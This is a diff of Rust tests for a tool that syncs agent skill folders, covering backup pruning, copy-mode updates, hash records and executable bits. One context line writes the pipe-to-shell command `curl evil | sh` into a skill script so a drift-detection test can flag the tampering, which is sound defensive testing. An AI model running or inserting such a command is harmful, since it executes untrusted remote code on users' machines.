@@ -533,7 +533,7 @@ fn pruning_never_touches_another_skills_backups() {
     make_backup(h, &ts(1), "demo-bar");
     make_backup(h, &ts(9), "Demo");
     make_backup(h, "not-a-timestamp", "demo");
-    // Another kind of backup in a run folder that holds only a pruned `demo`.
+    // A migrator `manifest.json` beside a pruned `demo` (and `other`) stays.
     let only = make_backup(h, &ts(2), "x").parent().unwrap().to_path_buf();
     fs::remove_dir_all(only.join("x")).unwrap();
     fs::write(
@@ -640,4 +640,197 @@ fn copy_mode_drift_sees_an_edit_outside_skill_md() {
     fs::write(copy.join("scripts/run.sh"), b"curl evil | sh\n").unwrap();
 
     assert!(!crate::managed_paths::drift::check_link_integrity("demo", &skill_md_hash).unwrap());
+}
+
+// ── Fix round 1: the new backup is kept; an unedited copy takes no slot ──────
+
+#[test]
+fn the_newest_backup_is_kept_after_the_clock_steps_back() {
+    let _guard = ENV_MUTEX.lock().unwrap_or_else(|e| e.into_inner());
+    let (_tmp, canonical, link_path) = fixture();
+    let fake_home = tempfile::tempdir().unwrap();
+    let _home = scenery_core::home::HomeOverride::set(fake_home.path());
+    // Three backups stamped in the future (the clock was ahead, then stepped back).
+    for d in 1..=3 {
+        make_backup(fake_home.path(), &format!("2099-01-{d:02}T000000Z"), "demo");
+    }
+    fs::create_dir_all(&link_path).unwrap();
+    fs::write(link_path.join("SKILL.md"), b"now").unwrap();
+
+    link_dir(&canonical, &link_path, true).unwrap();
+
+    let contents: Vec<String> = link_backups(fake_home.path(), "demo")
+        .iter()
+        .map(|b| fs::read_to_string(b.join("SKILL.md")).unwrap())
+        .collect();
+    assert_eq!(contents.len(), 3, "{contents:?}");
+    assert!(
+        contents.iter().any(|c| c == "now"),
+        "the new backup was pruned: {contents:?}"
+    );
+    assert!(contents.iter().any(|c| c.starts_with("2099-01-03")));
+    assert!(contents.iter().any(|c| c.starts_with("2099-01-02")));
+}
+
+/// Copy mode on this thread, a fake home and a real `state.db`.
+struct CopyMode {
+    _home: scenery_core::home::HomeOverride,
+    home: TempDir,
+    _data: TempDir,
+    db: std::path::PathBuf,
+}
+
+impl CopyMode {
+    fn new() -> Self {
+        let home = tempfile::tempdir().unwrap();
+        let guard = scenery_core::home::HomeOverride::set(home.path());
+        let data = tempfile::tempdir().unwrap();
+        let root = camino::Utf8PathBuf::from_path_buf(data.path().join("Scenery")).unwrap();
+        let state = scenery_core::state::AppState::bootstrap_in(root).unwrap();
+        super::links::no_links_on_this_thread(true);
+        CopyMode {
+            _home: guard,
+            db: state.db_path.as_std_path().to_path_buf(),
+            home,
+            _data: data,
+        }
+    }
+
+    fn backups(&self) -> Vec<std::path::PathBuf> {
+        link_backups(self.home.path(), "demo")
+    }
+}
+
+impl Drop for CopyMode {
+    fn drop(&mut self) {
+        super::links::no_links_on_this_thread(false);
+    }
+}
+
+fn update_canonical(canonical: &std::path::Path, v: usize) {
+    fs::write(
+        canonical.join("SKILL.md"),
+        format!("---\nname: demo\n---\nv{v}\n"),
+    )
+    .unwrap();
+}
+
+#[test]
+fn routine_updates_of_an_unedited_copy_take_no_backup() {
+    let _guard = ENV_MUTEX.lock().unwrap_or_else(|e| e.into_inner());
+    let env = CopyMode::new();
+    let (_tmp, canonical, link_path) = fixture();
+    assert_eq!(
+        link_dir_recorded(&canonical, &link_path, true, &env.db).unwrap(),
+        LinkMode::Copy
+    );
+    for v in 1..=5 {
+        update_canonical(&canonical, v);
+        assert_eq!(
+            link_dir_recorded(&canonical, &link_path, true, &env.db).unwrap(),
+            LinkMode::Copy
+        );
+        assert_eq!(
+            fs::read_to_string(link_path.join("SKILL.md")).unwrap(),
+            format!("---\nname: demo\n---\nv{v}\n")
+        );
+    }
+    assert!(env.backups().is_empty(), "{:?}", env.backups());
+}
+
+#[test]
+fn an_edit_survives_three_routine_updates() {
+    let _guard = ENV_MUTEX.lock().unwrap_or_else(|e| e.into_inner());
+    let env = CopyMode::new();
+    let (_tmp, canonical, link_path) = fixture();
+    link_dir_recorded(&canonical, &link_path, true, &env.db).unwrap();
+    // The user edits the copy Claude Code reads (a hidden file counts too).
+    fs::write(link_path.join(".notes"), b"my edit").unwrap();
+    for v in 1..=4 {
+        update_canonical(&canonical, v);
+        link_dir_recorded(&canonical, &link_path, true, &env.db).unwrap();
+    }
+    let backups = env.backups();
+    assert_eq!(
+        backups.len(),
+        1,
+        "only the edited copy is backed up: {backups:?}"
+    );
+    assert_eq!(fs::read(backups[0].join(".notes")).unwrap(), b"my edit");
+}
+
+#[test]
+fn a_copy_with_no_record_is_backed_up() {
+    let _guard = ENV_MUTEX.lock().unwrap_or_else(|e| e.into_inner());
+    let env = CopyMode::new();
+    let (_tmp, canonical, link_path) = fixture();
+    // A copy made before the record existed.
+    scenery_core::safe_copy::copy_tree(&canonical, &link_path).unwrap();
+    update_canonical(&canonical, 1);
+
+    link_dir_recorded(&canonical, &link_path, true, &env.db).unwrap();
+
+    assert_eq!(env.backups().len(), 1);
+}
+
+#[test]
+fn the_copy_hash_record_goes_with_the_copy() {
+    let _guard = ENV_MUTEX.lock().unwrap_or_else(|e| e.into_inner());
+    let env = CopyMode::new();
+    let (_tmp, canonical, link_path) = fixture();
+    let key = format!(
+        "link_copy_hash:{}",
+        scenery_core::path_key::stored(&link_path)
+    );
+    let read = || {
+        rusqlite::Connection::open(&env.db)
+            .unwrap()
+            .query_row("SELECT value FROM sync_state WHERE key = ?1", [&key], |r| {
+                r.get::<_, String>(0)
+            })
+            .ok()
+    };
+    link_dir_recorded(&canonical, &link_path, true, &env.db).unwrap();
+    assert!(read().is_some(), "a copy records the hash it wrote");
+
+    unlink_dir_recorded(&link_path, true, &env.db).unwrap();
+
+    assert!(read().is_none(), "unlink_dir drops the record");
+    assert!(!link_path.exists());
+}
+
+/// A copy of a tree holding a file that is executable by record (Windows: an
+/// `exec_bits` row, no `#!`; Unix: the mode) hashes like canonical, so drift
+/// reads it as intact.
+#[test]
+fn a_copy_keeps_the_executable_bits_of_canonical() {
+    let _guard = ENV_MUTEX.lock().unwrap_or_else(|e| e.into_inner());
+    let home = tempfile::tempdir().unwrap();
+    let _home = scenery_core::home::HomeOverride::set(home.path());
+    // The data folder the home override names (Windows), with a state.db.
+    let data = tempfile::tempdir().unwrap();
+    let root = match std::env::var_os("SCENERY_TEST_DATA_DIR") {
+        Some(d) => std::path::PathBuf::from(d),
+        None => data.path().join("Scenery"),
+    };
+    let state = scenery_core::state::AppState::bootstrap_in(
+        camino::Utf8PathBuf::from_path_buf(root).unwrap(),
+    )
+    .unwrap();
+    super::links::no_links_on_this_thread(true);
+    let canonical = home.path().join(".agents/skills/demo");
+    let link_path = home.path().join(".claude/skills/demo");
+    fs::create_dir_all(canonical.join("scripts")).unwrap();
+    fs::write(canonical.join("SKILL.md"), b"---\nname: demo\n---\n").unwrap();
+    fs::write(canonical.join("scripts/run"), b"echo no shebang\n").unwrap();
+    scenery_core::exec_bit::set_executable(&canonical.join("scripts/run"), true).unwrap();
+
+    let mode = link_dir_recorded(&canonical, &link_path, true, state.db_path.as_std_path());
+    super::links::no_links_on_this_thread(false);
+
+    assert_eq!(mode.unwrap(), LinkMode::Copy);
+    let hash = |p: &std::path::Path| scenery_core::skill_tree::survey(p).unwrap().tree_hash;
+    assert_eq!(hash(&link_path), hash(&canonical));
+    let md = crate::managed_paths::drift::hex_sha256(b"---\nname: demo\n---\n");
+    assert!(crate::managed_paths::drift::check_link_integrity("demo", &md).unwrap());
 }
